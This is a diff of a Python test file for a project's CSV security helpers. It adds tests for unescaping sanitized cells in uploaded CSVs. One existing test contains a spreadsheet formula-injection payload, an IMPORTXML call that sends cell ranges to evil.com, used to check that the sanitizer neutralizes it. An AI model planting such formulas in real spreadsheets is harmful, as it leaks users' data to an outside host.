@@ -26,12 +26,16 @@ from unittest.mock import Mock
 import pandas as pd
 import pytest
 
+from larpmanager.utils.io.restore import _FakeFile
+from larpmanager.utils.io.upload.csv_file import _read_uploaded_csv
 from larpmanager.utils.security import (
     FileSecurityError,
     normalize_filename,
     safe_filename,
     sanitize_csv_value,
     sanitize_dataframe,
+    unescape_csv_value,
+    unescape_dataframe,
     validate_file_size,
 )
 
@@ -266,7 +270,7 @@ class TestIntegrationScenarios:
 
     def test_data_exfiltration_attempt(self) -> None:
         """Test protection against data exfiltration via external references."""
-        dangerous = "=IMPORTXML(CONCAT(\"http://evil.com/?\",A1:A100),\"//\")"
+        dangerous = '=IMPORTXML(CONCAT("http://evil.com/?",A1:A100),"//")'
         result = sanitize_csv_value(dangerous)
         assert result.startswith("'")
 
@@ -277,3 +281,37 @@ class TestIntegrationScenarios:
         normalized = normalize_filename(dangerous)
         # Fullwidth = should normalize to regular =
         assert "=" in normalized or normalized.startswith("'")
+
+
+class TestCsvUploadUnescape:
+    """Uploaded cells are stored as typed, and the export escape is removed."""
+
+    def test_unescape_reverts_sanitize(self) -> None:
+        """Unescaping a sanitized value gives back the original value."""
+        for value in ("-15", "+39 333 1234567", "- first item", "=SUM(A1:A10)", "@user", "plain text", ""):
+            assert unescape_csv_value(sanitize_csv_value(value)) == value
+
+    def test_unescape_keeps_other_quotes(self) -> None:
+        """A leading quote not followed by a formula character is kept."""
+        assert unescape_csv_value("'quoted'") == "'quoted'"
+        assert unescape_csv_value("'") == "'"
+        assert unescape_csv_value(5) == 5
+
+    def test_unescape_dataframe(self) -> None:
+        """All cells of a DataFrame are unescaped."""
+        df = unescape_dataframe(pd.DataFrame({"name": ["'-5", "Alice"], "phone": ["'+391234", "'quoted"]}))
+        assert df.loc[0, "name"] == "-5"
+        assert df.loc[1, "name"] == "Alice"
+        assert df.loc[0, "phone"] == "+391234"
+        assert df.loc[1, "phone"] == "'quoted"
+
+    def test_uploaded_text_is_not_escaped(self) -> None:
+        """Cells starting with a formula character are read without an added quote."""
+        df = _read_uploaded_csv(_FakeFile(b"name,description\nOld age,- first item\nPhone,+39 333\n"))
+        assert df.loc[0, "description"] == "- first item"
+        assert df.loc[1, "description"] == "+39 333"
+
+    def test_exported_file_is_read_back(self) -> None:
+        """A cell escaped by an export is read back with its original value."""
+        df = _read_uploaded_csv(_FakeFile(b"name,cost\nOld age,'-15\n"))
+        assert df.loc[0, "cost"] == "-15"
